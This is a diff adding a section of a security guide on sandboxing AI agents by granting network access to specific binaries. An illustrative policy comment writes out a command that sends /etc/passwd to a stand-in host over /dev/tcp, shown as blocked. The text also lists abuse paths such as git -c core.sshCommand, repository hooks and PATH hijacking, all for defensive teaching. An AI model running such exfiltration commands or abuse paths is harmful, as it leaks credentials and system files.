@@ -1,0 +1,104 @@
+<section class="phase">
+  <div class="phase-num">S18</div>
+  <div class="week">Deep Dive · Agent Security</div>
+  <h2>Grant the network to a command, not to the agent.</h2>
+  <p class="goal">A per-agent network allowlist always ends up at allow-all, because the person maintaining it is the same person the approval prompts interrupt — Netflix shipped a deny-by-default policy with a weeks-long learn mode and a sudo-style escalation command, and reports that both failed before ownership moved to the platform team. What survived is a smaller unit of grant: the agent runs with no network at all and a central policy says a named binary may run in a zone that has one. That inversion works, and it works only while the named binary is not a general-purpose network client — which is a criterion you can test, and the reason <code class="inline">git</code> is a defensible entry on that list and <code class="inline">curl</code> can never be.</p>
+
+  <div class="step">
+    <div class="step-num">STEP 1</div>
+    <h3>Two different things are being granted, and you only review one.</h3>
+
+    <p>When a sandboxed agent needs to reach the network, there are two grants available and the industry defaults to the worse one. The <strong>session grant</strong> opens the sandbox's network for the duration of the run, scoped by destination: the agent may reach <code class="inline">github.com</code>, <code class="inline">registry.npmjs.org</code> and your artifact store. The <strong>command grant</strong> leaves the sandbox networkless and attaches reach to a specific executable: the agent may run <code class="inline">/usr/bin/git</code>, and <em>that process</em> gets a network namespace the agent itself does not have.</p>
+
+    <p>These are not the same control with different granularity. Under a session grant, every byte the agent can construct — a <code class="inline">python -c</code> one-liner, a shell redirect into <code class="inline">/dev/tcp</code>, an MCP server it starts itself — reaches the allowed destinations, because the authority sits on the namespace. Under a command grant, the agent's own process cannot open a socket at all; reach exists only inside processes whose argv you named. The first is a destination filter over ambient network authority; the second removes the ambient authority and hands back a specific, named capability. <a class="xref" href="/concepts/ambient-authority">Ambient authority</a> is the general shape of the mistake, and <a class="xref" href="/concepts/capability-tokens-and-attenuation">capability tokens and attenuation</a> is the general shape of the fix; this page is the one case where the capability is a program rather than a token.</p>
+
+    <div class="callout">
+      <p>The practical difference shows up in the audit record, which is the thing you will actually need. A session grant produces "agent <code class="inline">a-7741</code> had egress to three hosts for 42 minutes". A command grant produces "agent <code class="inline">a-7741</code> ran <code class="inline">git fetch origin</code> at 14:06 and held network for 1.3 seconds". Only the second answers a question after the fact. See <a class="xref" href="/deep-dives/agent-security/decision-receipts-and-audit">decision receipts and audit</a>.</p>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-num">STEP 2</div>
+    <h3>Owner-maintained allowlists converge to allow-all. This is structural, not cultural.</h3>
+
+    <p>The obvious design is to let each agent's owner maintain its network policy, deny by default, with a learn mode to seed the list. Netflix's December 2026 write-up on isolating and controlling its internal agents reports trying precisely that and abandoning it: constant approval prompts cost developers enough productivity that the policies degenerated into growing allowlists even after a weeks-long learn mode, a <code class="inline">sudo</code>-like escalate command with named zones did not fix it either, and ownership of policy moved to the platform team. That specific account comes through a third-party summary of the post rather than the post itself, so weight it as reported — but the mechanism it describes is derivable without it.</p>
+
+    <p>The derivation is short. The cost of an over-broad rule is paid later, diffusely, by someone else; the cost of a missing rule is paid immediately, by the person holding the keyboard, in the form of a failed run they must diagnose. Under that asymmetry, every individual decision to widen is locally correct, so a per-owner allowlist is a ratchet with no pawl. Learn mode does not help because it defines "normal" as "whatever happened in the two weeks the agent was least constrained" — it seeds the ratchet rather than resisting it. And an escalation command does not help either: as <a class="xref" href="/concepts/auto-approval-and-allowlists">auto-approval and allowlists</a> works through, any approval surface a user hits more than a few times a day stops being a decision and becomes a keystroke.</p>
+
+    <p>So the design question is not "how do we write a better allowlist" but "what unit of grant can a central team write once and leave alone". A destination list cannot be that unit, because destinations are per-project and change weekly. A command list can be, because the set of programs that legitimately need the network is small, shared across every project in the company, and nearly static.</p>
+  </div>
+
+  <div class="step">
+    <div class="step-num">STEP 3</div>
+    <h3>The mechanism: zones, an out-of-band proxy, and identity attached at the proxy.</h3>
+
+    <p>Concretely, the shape that Netflix describes has three parts. OS-native isolation gives the agent a separate network, filesystem and process namespace — <code class="inline">bubblewrap</code> on Linux, a restricted <code class="inline">seatbelt</code> profile on macOS — rather than a VM, so it is cheap enough to be the default tier, with full VMs held back for higher-risk work (the tiering logic is <a class="xref" href="/deep-dives/agent-security/sandbox-and-isolation-patterns">sandbox and isolation patterns</a>). Named <strong>zones</strong> describe reach: a networkless zone with no access at all, a full-network zone with access under the owner's identity. And an out-of-band man-in-the-middle proxy terminates L4/L7, TLS and DNS, enforces the policy, attaches a per-agent identity and logs to a central collector — so the agent never holds a valid credential of its own.</p>
+
+    <p>The policy then reads, in the post's own example, as a statement about a binary: <code class="inline">/usr/bin/git may run in the full_network zone</code>. The agent starts networkless and stays there; when it invokes that path, the launcher places the child process in the named zone for the life of that process.</p>
+
+<pre class="standalone"><span class="c-cm"># The shape of a command grant. Illustrative, not any vendor's syntax.</span>
+<span class="c-cm"># Default for every agent process:</span>
+zone: networkless
+
+<span class="c-cm"># Exceptions, written once, centrally, per binary:</span>
+grants:
+  - path:   /usr/bin/git          <span class="c-cm"># resolved path, pinned by digest</span>
+    argv:   [<span class="c-st">"fetch"</span>, <span class="c-st">"pull"</span>, <span class="c-st">"push"</span>, <span class="c-st">"ls-remote"</span>]
+    remote: <span class="c-st">"git.corp.example/*"</span>   <span class="c-cm"># enforced at the proxy, not by git</span>
+    zone:   full_network
+    <span class="c-cm"># NOT granted: --upload-pack, --exec, -c core.sshCommand, submodules</span>
+
+<span class="c-cm"># The agent's own process still cannot open a socket:</span>
+<span class="c-cm">#   python -c "import socket; socket.create_connection(...)"  -> EPERM</span>
+<span class="c-cm">#   bash -c "cat /etc/passwd > /dev/tcp/evil/443"             -> EPERM</span></pre>
+
+    <p>Note where the destination restriction lives. It is enforced at the proxy, which can also restrict to specific HTTP methods, paths or GraphQL mutations — not inside <code class="inline">git</code>, which has no notion of your policy. The command grant decides <em>who may speak</em>; the proxy decides <em>what may be said</em>. Conflating them is how people end up with a command grant that is a session grant wearing a binary's name.</p>
+  </div>
+
+  <div class="step">
+    <div class="step-num">STEP 4</div>
+    <h3>The criterion: a granted command must not be a general-purpose network client.</h3>
+
+    <p>Here is the test that decides whether a command belongs on the list, and it is sharper than "is this tool trusted". Ask: <em>can the agent, by choosing arguments alone, make this program carry an arbitrary payload to an arbitrary destination?</em> If yes, granting it the network is granting the agent the network, with an extra line in the log. This is <a class="xref" href="/concepts/confused-deputy">the confused deputy</a> in its purest form — the program has authority the caller lacks and takes instructions from the caller about how to use it.</p>
+
+    <ul>
+      <li><strong><code class="inline">curl</code>, <code class="inline">wget</code>, <code class="inline">nc</code>, <code class="inline">ssh</code>, <code class="inline">python</code>, <code class="inline">node</code>:</strong> never grantable. Each takes a destination and a body as arguments. A grant here is indistinguishable from a session grant and should be refused on sight.</li>
+      <li><strong><code class="inline">git</code>:</strong> grantable only with argument constraints. Un-constrained, it is a general client: a remote URL is an argument, <code class="inline">-c core.sshCommand=...</code> executes an arbitrary program, <code class="inline">--upload-pack</code> and <code class="inline">--exec</code> name binaries to run on the far side, and a submodule <code class="inline">.gitmodules</code> entry brings its own URL from inside the repository the agent is editing. Constrain the subcommand set, pin remotes at the proxy, and forbid <code class="inline">-c</code>.</li>
+      <li><strong>Package managers (<code class="inline">npm</code>, <code class="inline">pip</code>, <code class="inline">go</code>):</strong> grantable with a registry pinned at the proxy, and with the understanding that a package's install script is arbitrary code that will then run <em>inside</em> your networkless zone. That is the right failure mode — it runs without reach — but only if the zone is not inherited by children, which is the next step.</li>
+      <li><strong>A purpose-built shim you wrote:</strong> the best entry on the list. A <code class="inline">fetch-artifact</code> that takes an artifact ID and nothing else has no argument surface to abuse, and is the move that converts an un-grantable general client into a grantable specific one.</li>
+    </ul>
+
+    <p>The generalisation is worth stating plainly, because it is the reason this pattern is not just an ops trick: <strong>the narrowness of a command grant equals the narrowness of the granted program's argument surface, not the narrowness of your intention.</strong> Every flag the binary accepts is part of your policy whether you read the man page or not.</p>
+  </div>
+
+  <div class="step">
+    <div class="step-num">STEP 5</div>
+    <h3>Four ways the grant leaks, three of which are inheritance.</h3>
+
+    <p>The mechanism is sound and the implementations fail in predictable places. In descending order of how often they bite:</p>
+
+    <ul>
+      <li><strong>Child processes inherit the zone.</strong> If <code class="inline">git</code> runs in <code class="inline">full_network</code> and spawns a hook, a credential helper, a pager or a submodule fetch, those inherit the namespace unless the launcher re-confines them. A repository the agent is editing can place an executable at <code class="inline">.git/hooks/post-checkout</code>; that is attacker-controlled code running inside your network zone. Hooks must be disabled by configuration the agent cannot write, not by convention.</li>
+      <li><strong>The path is not the program.</strong> A grant on <code class="inline">/usr/bin/git</code> is a grant on whatever is at that path when the launcher resolves it. If the agent can write to anything on <code class="inline">PATH</code>, a user-writable directory earlier in the search order, or a shim directory a version manager owns, it can supply its own <code class="inline">git</code>. Pin by absolute path <em>and</em> verify a digest, and resolve before the sandbox hands control back.</li>
+      <li><strong>Shell wrappers launder the argv.</strong> <code class="inline">bash -c 'git fetch'</code> is a grant on <code class="inline">bash</code> if you match on the command line rather than on the executed binary. Match on the resolved executable at exec time; treat any interpreter in the grant position as a general client per the previous step.</li>
+      <li><strong>The file system is the exfiltration channel.</strong> A networkless agent that can write into a directory a granted command later uploads has egress on a delay. This is the file-staged version of the problem <a class="xref" href="/operations/safety-and-security/data-exfiltration-risks">data exfiltration risks</a> catalogues, and the reason a commit body and a branch name are content your proxy should be reading, not metadata it should be waving through.</li>
+    </ul>
+
+    <div class="callout warn">
+      <p>The credential story must be solved separately or the command grant creates a new problem. If <code class="inline">git</code> runs in a zone that authenticates as the human owner, you have replaced "the agent has network" with "the agent can push as me", which is strictly worse for attribution. The proxy attaching a per-agent identity is what makes this safe; a grant that works by lending the owner's token is not a grant, it is impersonation. <a class="xref" href="/deep-dives/agent-security/credential-delivery-to-the-sandbox">Credential delivery to the sandbox</a> has the full argument.</p>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-num">STEP 6</div>
+    <h3>What this buys, and what it does not.</h3>
+
+    <p>What it buys is a default that holds. A networkless default plus a short, central, nearly-static list of grantable binaries is a policy a platform team can write once and defend, because it does not need editing when a project adds a dependency — the registry was already granted, and the new dependency is a destination the proxy decides about, not a policy change. That is the whole reason it survives where the per-owner allowlist did not: the maintenance burden no longer scales with the number of projects.</p>
+
+    <p>What it does not buy is protection against anything the granted commands legitimately do. A prompt-injected agent that is allowed to <code class="inline">git push</code> to your repositories can still push malicious code; the grant narrowed <em>reach</em>, not <em>intent</em>, and <a class="xref" href="/concepts/blast-radius">blast radius</a> is still set by what the granted commands touch. It also does nothing for an agent whose real network exposure is an MCP server running beside it on the same host — that process is not inside the agent's namespace at all, which is the gap <a class="xref" href="/operations/safety-and-security/local-mcp-servers-on-the-endpoint">local MCP servers on the endpoint</a> is about.</p>
+
+    <div class="callout tip">
+      <p><strong>Do this:</strong> flip the default to networkless for the agent's own process and keep it there — if the agent can open a socket, nothing below matters. Write the grant list centrally, as paths pinned by digest with an argv allowlist, and apply the general-client test to every candidate: if arguments alone can choose destination and payload, refuse it and write a shim instead. Re-confine children rather than inheriting the zone, and disable repository-supplied hooks through configuration the agent cannot write. Keep destination policy at the proxy, where per-agent identity is attached and the log is written, so the record says which command reached what and for how long. Then audit the list quarterly by its length: a command-grant list that is growing is a destination allowlist that has not noticed what it became.</p>
+    </div>
+  </div>
+</section>
